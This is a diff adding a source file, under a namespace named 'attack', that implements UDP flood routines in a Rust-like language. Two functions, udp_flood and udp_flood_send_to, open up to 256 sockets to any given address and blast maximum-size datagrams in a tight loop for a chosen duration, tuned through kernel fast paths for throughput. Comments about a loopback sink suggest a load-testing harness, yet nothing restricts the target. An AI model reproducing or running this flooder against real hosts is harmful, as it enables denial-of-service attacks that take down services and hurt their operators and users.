@@ -1,0 +1,194 @@
+namespace attack;
+
+/// Maximum UDP payload carried in one IPv4 datagram (65535 - 20 IP - 8 UDP).
+pub const UDP_MAX_PAYLOAD: u64 = 65507u64;
+
+/// Fixed non-zero payload pattern. Repeated deterministically so every datagram has the
+/// requested exact length; a single buffer is allocated before the loop and reused.
+pub fn udp_payload(payload_len: u64) -> Vec<u8> {
+    let pattern: [u8; 16] = [0x42u8, 0x4cu8, 0x4fu8, 0x4fu8, 0x44u8, 0x4eu8, 0x45u8, 0x54u8, 0x30u8, 0x30u8, 0x32u8, 0x32u8, 0xdeu8, 0xadu8, 0xbeu8, 0xefu8]
+    let out: Vec<u8> = Vec.with_capacity<u8>(payload_len)
+    for i in 0..payload_len {
+        out.push(pattern[i & 15u64])
+    }
+    out
+}
+
+priv fn validate_udp_args(payload_len: u64, duration_ms: u64, sockets: u64) fails { AttackError } {
+    if payload_len == 0u64 || payload_len > UDP_MAX_PAYLOAD {
+        fail .BadArgument { arg: ARG_PAYLOAD_LEN }
+    }
+    if duration_ms == 0u64 {
+        fail .BadArgument { arg: ARG_DURATION_MS }
+    }
+    if sockets == 0u64 || sockets > 256u64 {
+        fail .BadArgument { arg: ARG_SOCKETS }
+    }
+}
+
+priv fn close_udp_fds(move fds: Vec<std.os.Fd>) needs { std.sys.Net } {
+    fds.drain_with { move fd => std.sys.Net.close_quiet(move fd) }
+}
+
+/// Connected-UDP flood: dials `sockets` connected datagram sockets to `addr`
+/// (`std.sys.dial_udp`, i.e. `connect(2)` on `SOCK_DGRAM`) and runs a tight
+/// `std.sys.Net.send(fd, payload)` loop round-robin across them. On an unconnected UDP
+/// socket the kernel resolves the route on every `sendto`; connecting once lets Linux use
+/// the cached route and `send`/`write` fast path. One payload buffer is built before timing
+/// starts; the loop allocates nothing per datagram. The monotonic clock is sampled once
+/// per 64 sends (and once at exit) to keep `clock_gettime` out of the innermost path.
+///
+/// `attempts` counts loop iterations, `successes` datagrams accepted by the kernel
+/// (`std.sys.Net.send` returned successfully; datagram send is all-or-nothing), `failures`
+/// `IoError`s. Loopback drops in the receiver's queue are invisible to the sender; compare
+/// with the sink's received count.
+pub fn udp_flood(
+    addr: std.sys.SocketAddr,
+    payload_len: u64,
+    duration_ms: u64,
+    sockets: u64,
+) -> Stats needs { std.sys.Net, std.sys.Clock } fails { std.sys.IoError, AttackError } {
+    validate_udp_args(payload_len, duration_ms, sockets)?
+    let fds: Vec<std.os.Fd> = Vec.with_capacity<std.os.Fd>(sockets)
+    let opened: u64 = 0u64
+    while opened < sockets {
+        let fd: std.os.Fd = try {
+            std.sys.dial_udp(addr)?
+        } catch {
+            err => {
+                close_udp_fds(move fds)
+                fail err
+            }
+        }
+        fds.push(move fd)
+        opened += 1u64
+    }
+    let payload: Vec<u8> = udp_payload(payload_len)
+    let timer: std.time.Timer = std.time.Timer.start()
+    let deadline_ns: u64 = duration_ms * 1_000_000u64
+    let stats: Stats = Stats {
+        attempts: 0u64,
+        successes: 0u64,
+        failures: 0u64,
+        abandoned: 0u64,
+        bytes_sent: 0u64,
+        bytes_received: 0u64,
+        elapsed_ns: 0u64,
+        max_inflight: sockets,
+    }
+    let next_sock: u64 = 0u64
+    let since_clock: u64 = 0u64
+    let elapsed_ns: u64 = 0u64
+    let done: bool = false
+    while !done {
+        let i: u64 = next_sock
+        let ok: bool = try {
+            std.sys.Net.send(fds[i], payload)?
+            stats.successes += 1u64
+            stats.bytes_sent += payload_len
+            true
+        } catch {
+            std.sys.IoError { .. } => {
+                stats.failures += 1u64
+                false
+            }
+        }
+        let _ = ok
+        stats.attempts += 1u64
+        next_sock = if next_sock + 1u64 >= sockets { 0u64 } else { next_sock + 1u64 }
+        since_clock += 1u64
+        if since_clock >= 64u64 {
+            since_clock = 0u64
+            let now_ns: u64 = timer.elapsed_ns()
+            if now_ns >= deadline_ns {
+                elapsed_ns = now_ns
+                done = true
+            }
+        }
+    }
+    if elapsed_ns == 0u64 {
+        elapsed_ns = timer.elapsed_ns()
+    }
+    close_udp_fds(move fds)
+    stats.elapsed_ns = elapsed_ns
+    stats
+}
+
+/// Unconnected-socket comparison variant: opens `sockets` plain UDP sockets and calls
+/// `std.sys.Net.send_to(fd, addr, payload)` each iteration. Same accounting as
+/// [[udp_flood]]; provided so the send_to-vs-connected-send difference can be measured.
+pub fn udp_flood_send_to(
+    addr: std.sys.SocketAddr,
+    payload_len: u64,
+    duration_ms: u64,
+    sockets: u64,
+) -> Stats needs { std.sys.Net, std.sys.Clock } fails { std.sys.IoError, AttackError } {
+    validate_udp_args(payload_len, duration_ms, sockets)?
+    let fds: Vec<std.os.Fd> = Vec.with_capacity<std.os.Fd>(sockets)
+    let opened: u64 = 0u64
+    while opened < sockets {
+        let fd: std.os.Fd = try {
+            std.sys.Net.socket(addr.family(), std.sys.SockKind.Datagram)?
+        } catch {
+            err => {
+                close_udp_fds(move fds)
+                fail err
+            }
+        }
+        fds.push(move fd)
+        opened += 1u64
+    }
+    let payload: Vec<u8> = udp_payload(payload_len)
+    let timer: std.time.Timer = std.time.Timer.start()
+    let deadline_ns: u64 = duration_ms * 1_000_000u64
+    let stats: Stats = Stats {
+        attempts: 0u64,
+        successes: 0u64,
+        failures: 0u64,
+        abandoned: 0u64,
+        bytes_sent: 0u64,
+        bytes_received: 0u64,
+        elapsed_ns: 0u64,
+        max_inflight: sockets,
+    }
+    let next_sock: u64 = 0u64
+    let since_clock: u64 = 0u64
+    let elapsed_ns: u64 = 0u64
+    let done: bool = false
+    while !done {
+        let i: u64 = next_sock
+        let ok: bool = try {
+            let n: u64 = std.sys.Net.send_to(fds[i], addr, payload)?
+            if n == payload_len {
+                stats.successes += 1u64
+                stats.bytes_sent += n
+            } else {
+                stats.failures += 1u64
+            }
+            true
+        } catch {
+            std.sys.IoError { .. } => {
+                stats.failures += 1u64
+                false
+            }
+        }
+        let _ = ok
+        stats.attempts += 1u64
+        next_sock = if next_sock + 1u64 >= sockets { 0u64 } else { next_sock + 1u64 }
+        since_clock += 1u64
+        if since_clock >= 64u64 {
+            since_clock = 0u64
+            let now_ns: u64 = timer.elapsed_ns()
+            if now_ns >= deadline_ns {
+                elapsed_ns = now_ns
+                done = true
+            }
+        }
+    }
+    if elapsed_ns == 0u64 {
+        elapsed_ns = timer.elapsed_ns()
+    }
+    close_udp_fds(move fds)
+    stats.elapsed_ns = elapsed_ns
+    stats
+}
